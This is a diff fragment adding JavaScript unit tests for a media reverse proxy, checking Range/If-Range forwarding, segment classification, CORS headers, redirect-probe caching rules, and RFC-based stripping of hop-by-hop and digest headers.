+        retryTargetRecords: [primaryTarget],
+        allowAutomaticRetry: false,
+        allowSameTargetRetry: false,
+      },
+      buildFetchOptions,
+    );
+    assert.equal(result.response.status, 206);
+    assert.equal(captured.length, 1);
+    assert.equal(captured[0].stripRangeValidator, true);
+    assert.equal(captured[0].range, "bytes=1024-2047");
+    assert.equal(captured[0].ifRange, null);
+  } finally {
+    proxyService.performUpstreamFetch = originalPerformUpstreamFetch;
+    proxyService.fetchAbsoluteWithRetryLoop = originalFetchAbsoluteWithRetryLoop;
+  }
+});
+
+test("playbackRelay initial fetch preserves client If-Range validator", async () => {
+  const relayTarget = new URL("https://cdn-b.test/media/video.mp4");
+  const request = new Request("https://worker.test/node/secret/__playback-relay/media/video.mp4", {
+    headers: { Range: "bytes=1024-2047", "If-Range": '"cdn-b-etag"' },
+  });
+  const requestTraits = {
+    isBigStream: true,
+    rangeHeader: "bytes=1024-2047",
+    ifRangeHeader: '"cdn-b-etag"',
+    canStripAuthOnProtocolFallback: false,
+  };
+  const buildFetchOptions = proxyService.createBuildFetchOptions(
+    {
+      request,
+      requestMethod: "GET",
+      requestTraits,
+      protocolFallback: false,
+      playbackRelayTargetUrl: relayTarget,
+    },
+    {
+      newHeaders: new Headers(request.headers),
+      adminCustomHeaders: new Set(),
+      preparedBody: null,
+      preparedBodyMode: "none",
+    },
+  );
+  const originalFetchAbsoluteWithRetryLoop = proxyService.fetchAbsoluteWithRetryLoop;
+  let capturedHeaders = null;
+  proxyService.fetchAbsoluteWithRetryLoop = async (state) => {
+    capturedHeaders = (await state.buildFetchOptions(state.absoluteUrl, state.fetchOptions))
+      .headers;
+    return {
+      response: new Response("partial", { status: 206 }),
+      finalUrl: state.absoluteUrl,
+      releaseFetchController() {},
+    };
+  };
+  try {
+    await proxyService.executeUpstreamFlow(
+      {
+        request,
+        requestUrl: new URL(request.url),
+        requestMethod: "GET",
+        proxyPath: "/media/video.mp4",
+        playbackRelayTargetUrl: relayTarget,
+        requestTraits,
+        node: { target: "https://origin-a.test" },
+        currentConfig: {},
+        nodeName: "node-a",
+        nodeKey: "secret",
+        linkVariant: "main",
+        entryMode: "path",
+        forceWorkerProxy: true,
+        routingDecisionMode: "simple",
+        protocolFallback: false,
+        upstreamTimeoutMs: 8000,
+        upstreamRetryAttempts: 0,
+        requestLifecycle: null,
+        effectiveMediaAuthMode: "auto",
+        dynamicCors: {},
+      },
+      {
+        newHeaders: new Headers(request.headers),
+        adminCustomHeaders: new Set(),
+        preparedBody: null,
+        preparedBodyMode: "none",
+        retryTargetRecords: [],
+        allowAutomaticRetry: false,
+        allowSameTargetRetry: false,
+      },
+      buildFetchOptions,
+    );
+    assert.equal(capturedHeaders.get("Range"), "bytes=1024-2047");
+    assert.equal(capturedHeaders.get("If-Range"), '"cdn-b-etag"');
+  } finally {
+    proxyService.fetchAbsoluteWithRetryLoop = originalFetchAbsoluteWithRetryLoop;
+  }
+});
+
+test("classifyRequest treats HLS/DASH fMP4 segments as segment and handles lowercase static/download flags", () => {
+  for (const urlText of [
+    "https://worker.test/Videos/1/hls1/main/0.mp4",
+    "https://worker.test/Videos/1/hls1/main/-1.mp4",
+    "https://worker.test/Videos/1/dash/segment_1.mp4",
+    "https://worker.test/Videos/1/hls1/main/0.fmp4",
+    "https://worker.test/Videos/1/dash/video_1.cmfv",
+    "https://worker.test/Videos/1/dash/audio_1.cmfa",
+  ]) {
+    const url = new URL(urlText);
+    const traits = proxyService.classifyRequest(
+      new Request(url),
+      url.pathname,
+      url,
+      {},
+      {
+        directHlsDash: true,
+      },
+    );
+    assert.equal(traits.isSegment, true, `${urlText} should be segment`);
+    assert.equal(traits.isBigStream, false, `${urlText} should not be bigStream`);
+    assert.equal(traits.directHlsDash, true, `${urlText} should match directHlsDash`);
+  }
+
+  for (const urlText of [
+    "https://worker.test/custom/media.ts?static=true",
+    "https://worker.test/custom/media.m4s?download=true",
+  ]) {
+    const url = new URL(urlText);
+    const traits = proxyService.classifyRequest(new Request(url), url.pathname, url, {});
+    assert.equal(traits.isSegment, false, `${urlText} should be whole media stream`);
+    assert.equal(traits.isBigStream, true, `${urlText} should be bigStream`);
+  }
+
+  const hlsWithStatic = new URL("https://worker.test/Videos/1/hls1/main/0.mp4?static=true");
+  const hlsStaticTraits = proxyService.classifyRequest(
+    new Request(hlsWithStatic),
+    hlsWithStatic.pathname,
+    hlsWithStatic,
+    {},
+  );
+  assert.equal(hlsStaticTraits.isSegment, true);
+  assert.equal(hlsStaticTraits.isBigStream, false);
+});
+
+test("CORS response headers expose Accept-Ranges for browser Range clients", () => {
+  const headers = getCorsHeadersForResponse(
+    {},
+    new Request("https://worker.test/Videos/1/stream.mp4", {
+      headers: { Origin: "https://player.test" },
+    }),
+  );
+  assert.match(headers["Access-Control-Expose-Headers"], /\bContent-Length\b/);
+  assert.match(headers["Access-Control-Expose-Headers"], /\bContent-Range\b/);
+  assert.match(headers["Access-Control-Expose-Headers"], /\bAccept-Ranges\b/);
+  assert.match(headers["Access-Control-Expose-Headers"], /\bETag\b/);
+});
+
+test("entry direct range HEAD probe strips Range/If-Range, skips caching 4xx/5xx, and respects Cache-Control no-store", async () => {
+  isolateState.EntryDirectRangeProbeCache.clear();
+  const originalPerformFetch = proxyService.performFetchWithTimeout;
+  const originalRecordLog = proxyService.recordEntryDirectRangeProbeAccessLog;
+  proxyService.recordEntryDirectRangeProbeAccessLog = () => {};
+  const capturedHeaders = [];
+  let statusToReturn = 405;
+  let cacheControlToReturn = "";
+  let expiresToReturn = "";
+  let probeCount = 0;
+  proxyService.performFetchWithTimeout = async (url, buildFetchOptions, options = {}) => {
+    probeCount += 1;
+    const built = await buildFetchOptions(url, options);
+    capturedHeaders.push(built.headers);
+    const headers = {};
+    if (statusToReturn >= 300 && statusToReturn < 400)
+      headers.Location = "https://cdn.test/signed/stream?token=abc";
+    if (cacheControlToReturn) headers["Cache-Control"] = cacheControlToReturn;
+    if (expiresToReturn) headers.Expires = expiresToReturn;
+    return {
+      response: new Response(null, { status: statusToReturn, headers }),
+      finalUrl: null,
+      releaseFetchController() {},
+    };
+  };
+  const buildExecution = (nodeName) => ({
+    request: new Request("https://worker.test/node/secret/Videos/1/stream.mp4", {
+      headers: { Range: "bytes=0-1023", "If-Range": '"etag-1"' },
+    }),
+    requestMethod: "GET",
+    requestTraits: {
+      isBigStream: true,
+      rangeHeader: "bytes=0-1023",
+      ifRangeHeader: '"etag-1"',
+    },
+    nodeName,
+    nodeKey: "secret",
+    nodeDerivedCacheRevision: "rev-1",
+    entryMode: "path",
+    linkVariant: "main",
+    dynamicCors: {},
+    finalOrigin: "*",
+    enableH3: false,
+    forceH1: false,
+    imageCacheMaxAge: 3600,
+    upstreamTimeoutMs: 8000,
+    entryRoutingDecision: { dataPlaneMode: "entry_direct", reason: "entry_direct_media" },
+  });
+  const baseBuildFetchOptions = async () => ({
+    method: "HEAD",
+    headers: new Headers({ Range: "bytes=0-1023", "If-Range": '"etag-1"' }),
+  });
+  try {
+    for (const status of [405, 416, 503]) {
+      statusToReturn = status;
+      const before = probeCount;
+      await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+        buildExecution(`node-${status}`),
+        new URL("https://origin-a.test"),
+        baseBuildFetchOptions,
+        { reason: "entry_direct_media" },
+      );
+      await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+        buildExecution(`node-${status}`),
+        new URL("https://origin-a.test"),
+        baseBuildFetchOptions,
+        { reason: "entry_direct_media" },
+      );
+      assert.equal(probeCount - before, 2, `status ${status} must not be negative-cached`);
+    }
+    assert.equal(capturedHeaders[0].get("Range"), null);
+    assert.equal(capturedHeaders[0].get("If-Range"), null);
+
+    statusToReturn = 302;
+    cacheControlToReturn = "no-store";
+    const beforeNoStore = probeCount;
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-nostore"),
+      new URL("https://origin-a.test"),
+      baseBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-nostore"),
+      new URL("https://origin-a.test"),
+      baseBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    assert.equal(probeCount - beforeNoStore, 2, "3xx with Cache-Control: no-store must not cache");
+
+    cacheControlToReturn = "s-maxage=0";
+    expiresToReturn = "";
+    const beforeSMaxAgeZero = probeCount;
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-smaxage-zero"),
+      new URL("https://origin-a.test"),
+      baseBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-smaxage-zero"),
+      new URL("https://origin-a.test"),
+      baseBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    assert.equal(
+      probeCount - beforeSMaxAgeZero,
+      2,
+      "3xx with Cache-Control: s-maxage=0 must not cache",
+    );
+
+    cacheControlToReturn = "";
+    expiresToReturn = "Wed, 01 Jan 2020 00:00:00 GMT";
+    const beforeExpired = probeCount;
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-expired"),
+      new URL("https://origin-a.test"),
+      baseBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-expired"),
+      new URL("https://origin-a.test"),
+      baseBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    assert.equal(probeCount - beforeExpired, 2, "3xx with past Expires must not cache");
+  } finally {
+    proxyService.performFetchWithTimeout = originalPerformFetch;
+    proxyService.recordEntryDirectRangeProbeAccessLog = originalRecordLog;
+    isolateState.EntryDirectRangeProbeCache.clear();
+  }
+});
+
+test("binary media Range fetches force Accept-Encoding identity while non-range manifests keep client header", async () => {
+  const buildHeaders = async (url, requestTraits, extraHeaders = {}) => {
+    const request = new Request(url, {
+      headers: { "Accept-Encoding": "gzip, br", ...extraHeaders },
+    });
+    const buildFetchOptions = proxyService.createBuildFetchOptions(
+      { request, requestMethod: "GET", requestTraits, protocolFallback: false },
+      {
+        newHeaders: new Headers(request.headers),
+        adminCustomHeaders: new Set(),
+        preparedBody: null,
+        preparedBodyMode: "none",
+      },
+    );
+    return (await buildFetchOptions(new URL(url))).headers;
+  };
+  assert.equal(
+    (
+      await buildHeaders(
+        "https://origin.test/Videos/1/stream.mp4",
+        { isBigStream: true, rangeHeader: "bytes=0-1023" },
+        { Range: "bytes=0-1023" },
+      )
+    ).get("Accept-Encoding"),
+    "identity",
+  );
+  assert.equal(
+    (
+      await buildHeaders(
+        "https://origin.test/Videos/1/hls1/main/0.mp4",
+        { isSegment: true, rangeHeader: "bytes=0-511" },
+        { Range: "bytes=0-511" },
+      )
+    ).get("Accept-Encoding"),
+    "identity",
+  );
+  assert.equal(
+    (await buildHeaders("https://origin.test/Videos/1/master.m3u8", { isManifest: true })).get(
+      "Accept-Encoding",
+    ),
+    "gzip, br",
+  );
+});
+
+test("RFC 9110 §7.6.1 strips Connection-nominated hop-by-hop headers while preserving 101 Upgrade", async () => {
+  const req = new Request("https://proxy.test/node/System/Info", {
+    headers: {
+      Connection: "keep-alive, X-Client-Hop, X-Another-Hop",
+      "X-Client-Hop": "secret",
+      "X-Another-Hop": "secret-2",
+      "X-Keep-Me": "ok",
+    },
+  });
+  const transport = await proxyService.buildProxyRequestState(
+    req,
+    { target: "https://origin.test", headers: {} },
+    "/System/Info",
+    new URL(req.url),
+    "198.51.100.10",
+    { isWsUpgrade: false },
+    false,
+    [createTargetRecord("https://origin.test")],
+  );
+  assert.equal(transport.newHeaders.get("Connection"), null);
+  assert.equal(transport.newHeaders.get("X-Client-Hop"), null);
+  assert.equal(transport.newHeaders.get("X-Another-Hop"), null);
+  assert.equal(transport.newHeaders.get("X-Keep-Me"), "ok");
+
+  const normalResp = new Response("ok", {
+    status: 200,
+    headers: {
+      "Alt-Svc": 'h3="origin.real.example:8443"; ma=86400',
+      Connection: "X-Upstream-Hop, Upgrade",
+      "X-Upstream-Hop": "leak",
+      Upgrade: "h2c",
+      "Proxy-Authenticate": "Basic",
+      "Proxy-Authorization": "Basic abc",
+      "X-End-To-End": "stay",
+    },
+  });
+  const normalHeaders = proxyService.buildProxyResponseHeaders(
+    normalResp,
+    req,
+    {},
+    "*",
+    {},
+    {
+      enableH3: true,
+      forceH1: false,
+    },
+  );
+  assert.equal(normalHeaders.get("Alt-Svc"), null);
+  assert.equal(normalHeaders.get("Connection"), null);
+  assert.equal(normalHeaders.get("X-Upstream-Hop"), null);
+  assert.equal(normalHeaders.get("Upgrade"), null);
+  assert.equal(normalHeaders.get("Proxy-Authenticate"), null);
+  assert.equal(normalHeaders.get("Proxy-Authorization"), null);
+  assert.equal(normalHeaders.get("X-End-To-End"), "stay");
+
+  const upgradeHeaders = new Headers({
+    Connection: "Upgrade, X-Hop-Only",
+    Upgrade: "websocket",
+    "X-Hop-Only": "drop",
+  });
+  const wsHeaders = proxyService.buildProxyResponseHeaders(
+    { status: 101, headers: upgradeHeaders },
+    req,
+    {},
+    "*",
+    { isWsUpgrade: true },
+  );
+  assert.equal(wsHeaders.get("Connection"), "Upgrade");
+  assert.equal(wsHeaders.get("Upgrade"), "websocket");
+  assert.equal(wsHeaders.get("X-Hop-Only"), null);
+
+  const bare101Headers = proxyService.buildProxyResponseHeaders(
+    { status: 101, headers: new Headers() },
+    req,
+    {},
+    "*",
+    { isWsUpgrade: true },
+  );
+  assert.equal(bare101Headers.get("Connection"), null);
+
+  const postWsReq = new Request("https://proxy.test/node/embywebsocket", {
+    method: "POST",
+    headers: { Upgrade: "websocket", Connection: "Upgrade" },
+  });
+  assert.equal(
+    proxyService.classifyRequest(postWsReq, "/embywebsocket", new URL(postWsReq.url), {})
+      .isWsUpgrade,
+    false,
+  );
+  const getWsReq = new Request("https://proxy.test/node/embywebsocket", {
+    method: "GET",
+    headers: { Upgrade: "websocket", Connection: "Upgrade" },
+  });
+  assert.equal(
+    proxyService.classifyRequest(getWsReq, "/embywebsocket", new URL(getWsReq.url), {}).isWsUpgrade,
+    true,
+  );
+
+  const forceH1Transport = await proxyService.buildProxyRequestState(
+    new Request("https://proxy.test/node/System/Info"),
+    { target: "https://origin.test", headers: {} },
+    "/System/Info",
+    new URL("https://proxy.test/node/System/Info"),
+    "198.51.100.10",
+    { isWsUpgrade: false },
+    true,
+    [createTargetRecord("https://origin.test")],
+  );
+  assert.equal(forceH1Transport.newHeaders.get("Connection"), null);
+
+  const fallbackFetchOptions = proxyService.createBuildFetchOptions(
+    {
+      request: new Request("https://proxy.test/node/Videos/1/stream.mp4"),
+      requestMethod: "GET",
+      requestTraits: { isBigStream: true },
+      protocolFallback: true,
+    },
+    forceH1Transport,
+  );
+  const fallbackInit = await fallbackFetchOptions(
+    new URL("https://origin.test/Videos/1/stream.mp4"),
+    {
+      protocolFallbackRetry: true,
+      stripAuthOnProtocolFallback: false,
+    },
+  );
+  assert.equal(fallbackInit.headers.get("Connection"), null);
+});
+
+test("RFC 9530 removes Content-Digest and Repr-Digest on rewritten and synthetic responses", () => {
+  const playbackHeaders = sanitizePlaybackInfoSerializedResponseHeaders(
+    new Headers({
+      "Content-Type": "application/json",
+      "Content-Digest": "sha-256=:abc:",
+      "Repr-Digest": "sha-256=:def:",
+      Digest: "SHA-256=ghi",
+      "Content-MD5": "jkl",
+      ETag: '"123"',
+    }),
+  );
+  for (const name of ["Content-Digest", "Repr-Digest", "Digest", "Content-MD5", "ETag"])
+    assert.equal(playbackHeaders.get(name), null, `playback should strip ${name}`);
+
+  const errorState = buildProxyErrorState(
+    { requestMethod: "GET" },
+    {
+      response: new Response("<html>err</html>", {
+        status: 502,
+        headers: {
+          "Content-Type": "text/html",
+          "Content-Digest": "sha-256=:abc:",
+          "Repr-Digest": "sha-256=:def:",
+        },
+      }),
+    },
+    { status: 502, message: "bad gateway" },
+  );
+  assert.equal(errorState.response.headers.get("Content-Digest"), null);
+  assert.equal(errorState.response.headers.get("Repr-Digest"), null);
+
+  const redirectHeaders = new Headers({
+    "Content-Digest": "sha-256=:abc:",
+    "Repr-Digest": "sha-256=:def:",
+    Digest: "SHA-256=ghi",
+    "Content-MD5": "jkl",
+    Location: "https://cdn.example/video.mp4",
+  });
+  sanitizeSyntheticRedirectHeaders(redirectHeaders);
+  for (const name of ["Content-Digest", "Repr-Digest", "Digest", "Content-MD5"])
+    assert.equal(redirectHeaders.get(name), null, `synthetic redirect should strip ${name}`);
+  assert.equal(redirectHeaders.get("Location"), "https://cdn.example/video.mp4");
+});
+
+test("executeUpstreamFlow leaves 304 Not Modified untouched and POST->GET strips representation headers", async () => {
+  const originalFetch = proxyService.fetchUpstreamWithRetryLoop;
+  const originalAbsoluteFetch = proxyService.fetchAbsoluteWithRetryLoop;
+  try {
+    proxyService.fetchUpstreamWithRetryLoop = async () => ({
+      response: new Response(null, { status: 304, statusText: "Not Modified" }),
+      finalUrl: new URL("https://origin.test/Items/1/Images/Primary"),
+      targetRecord: createTargetRecord("https://origin.test"),
+      releaseFetchController: () => {},
+    });
+    const execution = {
+      request: new Request("https://proxy.test/node/Items/1/Images/Primary"),
+      requestMethod: "GET",
+      requestUrl: new URL("https://proxy.test/node/Items/1/Images/Primary"),
+      proxyPath: "/Items/1/Images/Primary",
+      node: { target: "https://origin.test" },
+      nodeName: "node",
+      nodeKey: "",
+      currentConfig: {},
+      requestTraits: { isImage: true },
+      upstreamTimeoutMs: 5000,
+      upstreamRetryAttempts: 0,
+      protocolFallback: false,
+      routingDecisionMode: "simplified",
+    };
+    const state = await proxyService.executeUpstreamFlow(
+      execution,
+      {
+        newHeaders: new Headers(),
+        preparedBody: null,
+        preparedBodyMode: "none",
+        retryTargetRecords: [createTargetRecord("https://origin.test")],
+        allowAutomaticRetry: true,
+        allowSameTargetRetry: true,
+      },
+      async () => ({}),
+    );
+    assert.equal(state.response.status, 304);
+    assert.notEqual(state.redirectTrace?.terminalMode, "invalid_redirect_target");
+
+    // 302 -> 304：循环正常退出后，收尾也不应把 304 误标成 upstream_redirect_passthrough。
+    proxyService.fetchUpstreamWithRetryLoop = async () => ({
+      response: new Response(null, {
+        status: 302,
+        statusText: "Found",
+        headers: { Location: "https://origin.test/Items/1/Images/Primary?v=2" },
+      }),
+      finalUrl: new URL("https://origin.test/Items/1/Images/Primary"),
+      targetRecord: createTargetRecord("https://origin.test"),
+      releaseFetchController: () => {},
+    });
+    proxyService.fetchAbsoluteWithRetryLoop = async () => ({
+      response: new Response(null, { status: 304, statusText: "Not Modified" }),
+      finalUrl: new URL("https://origin.test/Items/1/Images/Primary?v=2"),
+      targetRecord: createTargetRecord("https://origin.test"),
+      releaseFetchController: () => {},
+    });
+    const redirectThen304 = await proxyService.executeUpstreamFlow(
+      { ...execution },
+      {
+        newHeaders: new Headers(),
+        preparedBody: null,
+        preparedBodyMode: "none",
+        retryTargetRecords: [createTargetRecord("https://origin.test")],
+        allowAutomaticRetry: true,
+        allowSameTargetRetry: true,
+      },
+      async () => ({}),
+    );
+    assert.equal(redirectThen304.response.status, 304);
+    assert.equal(redirectThen304.redirectTrace?.terminalMode, "proxied_follow");
+    assert.equal(redirectThen304.redirectTrace?.finalStatus, 304);
+
+    proxyService.fetchUpstreamWithRetryLoop = async () => ({
+      response: new Response(null, {
+        status: 302,
+        statusText: "Found",
+        headers: { Location: "https://cdn.test/poster.jpg" },
+      }),
+      finalUrl: new URL("https://origin.test/Items/1/Images/Primary"),
+      targetRecord: createTargetRecord("https://origin.test"),
+      releaseFetchController: () => {},
+    });
+    proxyService.fetchAbsoluteWithRetryLoop = async () => {
+      throw new Error("cdn_unreachable");
+    };
+    const fallbackState = await proxyService.executeUpstreamFlow(
+      { ...execution },
+      {
+        newHeaders: new Headers(),
+        preparedBody: null,
+        preparedBodyMode: "none",
+        retryTargetRecords: [createTargetRecord("https://origin.test")],
+        allowAutomaticRetry: true,
+        allowSameTargetRetry: true,
+      },
+      async () => ({}),
+    );
+    assert.equal(fallbackState.response.status, 302);
+    assert.equal(fallbackState.response.statusText, "Found");
+  } finally {
+    proxyService.fetchUpstreamWithRetryLoop = originalFetch;
+    proxyService.fetchAbsoluteWithRetryLoop = originalAbsoluteFetch;
+  }
+
+  const postReq = new Request("https://proxy.test/node/Submit", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json",
+      "Content-Encoding": "gzip",
+      "Content-Language": "en",
+      "Content-Location": "/old",
+      "Content-Digest": "sha-256=:abc:",
+      "Repr-Digest": "sha-256=:def:",
+      Digest: "SHA-256=ghi",
+      "Content-MD5": "jkl",
+      "Content-Length": "42",
+    },
+  });
+  const buildFetchOptions = proxyService.createBuildFetchOptions(
+    { request: postReq, requestMethod: "POST", requestTraits: {}, protocolFallback: false },
+    {
+      newHeaders: new Headers(postReq.headers),
+      adminCustomHeaders: new Set(),
+      preparedBody: null,
+      preparedBodyMode: "none",
+    },
+  );
+  const downgraded = await buildFetchOptions(new URL("https://origin.test/Next"), {
+    method: "GET",
+    bodyMode: "none",
+    body: null,
+  });
+  for (const name of [
+    "Content-Length",
+    "Content-Type",
+    "Content-Encoding",
+    "Content-Language",
+    "Content-Location",
+    "Content-Digest",
+    "Content-MD5",
+    "Digest",
+    "Repr-Digest",
+  ])
+    assert.equal(downgraded.headers.get(name), null, `POST->GET should strip ${name}`);
+});
+
+test("HEAD error/firewall/rate-limit/invalid-target return empty body, 429 sends Retry-After, and OPTIONS varies on ACRH", async () => {
+  const errResp = proxyService.buildErrorResponse(
+    {
+      request: new Request("https://proxy.test/node/System/Info", { method: "HEAD" }),
+      requestMethod: "HEAD",
+      finalOrigin: "*",
+      requestTraits: {},
+      currentConfig: { logEnabled: false },
+    },
+    new Error("boom"),
+  );
+  assert.equal(errResp.status, 502);
+  assert.equal(await errResp.text(), "");
+
+  const fwResp = proxyService.evaluateFirewall(
+    { ipBlacklist: "198.51.100.77" },
+    "198.51.100.77",
+    "US",
+    "*",
+    "HEAD",
+  );
+  assert.equal(fwResp.status, 403);
+  assert.equal(await fwResp.text(), "");
+
+  const rlConfig = { rateLimitRpm: 1 };
+  const traits = { isPlaybackCriticalRequest: false };
+  assert.equal(
+    proxyService.applyRateLimit(rlConfig, "198.51.100.78", traits, 1000, "*", null, false, "HEAD"),
+    null,
+  );
+  const rlResp = proxyService.applyRateLimit(
+    rlConfig,
+    "198.51.100.78",
+    traits,
+    1000,
+    "*",
+    null,
+    false,
+    "HEAD",
+  );
+  assert.equal(rlResp.status, 429);
+  assert.equal(await rlResp.text(), "");
+  assert.equal(rlResp.headers.get("Retry-After"), "60");
+
+  const { invalidResponse } = proxyService.parseTargetRecords({ target: "" }, "*", {
+    requestMethod: "HEAD",
+  });
+  assert.equal(invalidResponse.status, 502);
+  assert.equal(await invalidResponse.text(), "");
+
+  const optReq = new Request("https://proxy.test/node/System/Info", {
+    method: "OPTIONS",
+    headers: {
+      Origin: "https://app.test",
+      "Access-Control-Request-Headers": "X-Custom-Token",
+    },
+  });
+  const optResp = proxyService.buildOptionsResponse({
+    request: optReq,
+    finalOrigin: "https://app.test",
+    dynamicCors: getCorsHeadersForResponse({}, optReq, "https://app.test"),
+  });
+  const varyParts = String(optResp.headers.get("Vary") || "")
+    .split(",")
+    .map((item) => item.trim().toLowerCase());
+  assert.ok(varyParts.includes("access-control-request-headers"));
+  assert.ok(varyParts.includes("origin"));
+});
+
+test("entry direct range probe lets s-maxage override max-age per RFC 9111 §5.2.2.10", async () => {
+  const originalPerformFetch = proxyService.performFetchWithTimeout;
+  const originalRecordLog = proxyService.recordEntryDirectRangeProbeAccessLog;
+  let probeCount = 0;
+  proxyService.recordEntryDirectRangeProbeAccessLog = () => {};
+  proxyService.performFetchWithTimeout = async () => {
+    probeCount += 1;
+    return {
+      response: new Response(null, {
+        status: 302,
+        headers: {
+          Location: "https://cdn.example/video.mp4",
+          "Cache-Control": "s-maxage=30, max-age=0",
+        },
+      }),
+      releaseFetchController: () => {},
+    };
+  };
+  const buildExecution = (nodeName) => ({
+    nodeName,
+    nodeKey: "",
+    nodeDerivedCacheRevision: "rev",
+    entryMode: "kv_route",
+    proxyPath: "/Videos/1/stream.mp4",
+    requestMethod: "GET",
+    requestUrl: new URL(`https://proxy.test/${nodeName}/Videos/1/stream.mp4`),
+    request: new Request(`https://proxy.test/${nodeName}/Videos/1/stream.mp4`),
+    dynamicCors: {},
+    finalOrigin: "*",
+    requestTraits: { isBigStream: true, rangeHeader: "bytes=0-1" },
+    enableH3: true,
+    forceH1: false,
+    imageCacheMaxAge: 86400,
+    upstreamTimeoutMs: 5000,
+    linkVariant: "main",
+  });
+  const noopBuildFetchOptions = async () => ({ headers: new Headers() });
+  try {
+    isolateState.EntryDirectRangeProbeCache.clear();
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-smaxage-wins"),
+      new URL("https://origin-a.test"),
+      noopBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    await proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+      buildExecution("node-smaxage-wins"),
+      new URL("https://origin-a.test"),
+      noopBuildFetchOptions,
+      { reason: "entry_direct_media" },
+    );
+    assert.equal(probeCount, 1, "s-maxage=30 must override max-age=0 for shared probe cache");
+  } finally {
+    proxyService.performFetchWithTimeout = originalPerformFetch;
+    proxyService.recordEntryDirectRangeProbeAccessLog = originalRecordLog;
+    isolateState.EntryDirectRangeProbeCache.clear();
+  }
 });
